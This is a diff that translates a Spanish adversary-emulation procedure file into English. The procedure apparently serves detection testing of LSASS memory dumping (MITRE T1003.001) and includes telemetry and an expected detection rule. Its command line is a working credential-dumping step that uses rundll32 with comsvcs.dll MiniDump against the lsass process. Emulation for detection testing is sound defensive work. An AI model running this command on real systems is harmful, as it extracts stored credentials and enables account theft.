@@ -1,17 +1,17 @@
-# T1003.001 - Volcado de memoria de LSASS
-# Procedimiento de fase 2. Benigno, en laboratorio autorizado. El marcador viaja
-# en la linea de comandos (Sysmon EID 1) para correlacion de nivel 1.
+# T1003.001 - LSASS memory dump
+# Phase 2 procedure. Benign, in an authorized lab. The marker travels
+# on the command line (Sysmon EID 1) for level 1 correlation.
 id: proc-lsass-dump
 version: 1.0.0
 technique_id: T1003.001
 tactics: [credential-access]
-name: 'Volcado de memoria de LSASS'
-description: 'Volcado de memoria de LSASS (emulacion benigna, marcador en la linea de comandos).'
+name: 'LSASS memory dump'
+description: 'LSASS memory dump (benign emulation, marker on the command line).'
 platform: windows
 executor: powershell
 risk: R3
-source: propio
-license: interno
+source: own
+license: internal
 command: |
   Write-Output "aidversary-run:{marker}"
   cmd /c echo aidversary-run:{marker} & rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump (Get-Process lsass).Id %TEMP%\aidv_{marker}.dmp full
@@ -20,12 +20,12 @@ cleanup: |
   cmd /c del %TEMP%\aidv_{marker}.dmp
 cleanup_verify: 'cmd /c dir %TEMP%\aidv_{marker}.dmp'
 requires:
-  - 'elevacion(evildev)'
-  - 'credencial(evilcorp, jdoe)'
+  - 'elevation(evildev)'
+  - 'credential(evilcorp, jdoe)'
 provides:
-  - 'credencial_lsass(evilcorp)'
+  - 'lsass_credential(evilcorp)'
 telemetry:
-  - description: 'Creacion de proceso con el marcador: comsvcs.dll'
+  - description: 'Process creation with the marker: comsvcs.dll'
     logsource: sysmon
     event_id: 1
     indicators: ['{marker}', 'comsvcs.dll']
@@ -34,4 +34,4 @@ telemetry:
 expected_detections:
   - rule_name: 'AIDV LSASS Memory Access'
     technique_id: T1003.001
-    description: 'Deteccion de Volcado de memoria de LSASS.'
+    description: 'Detection of LSASS memory dump.'
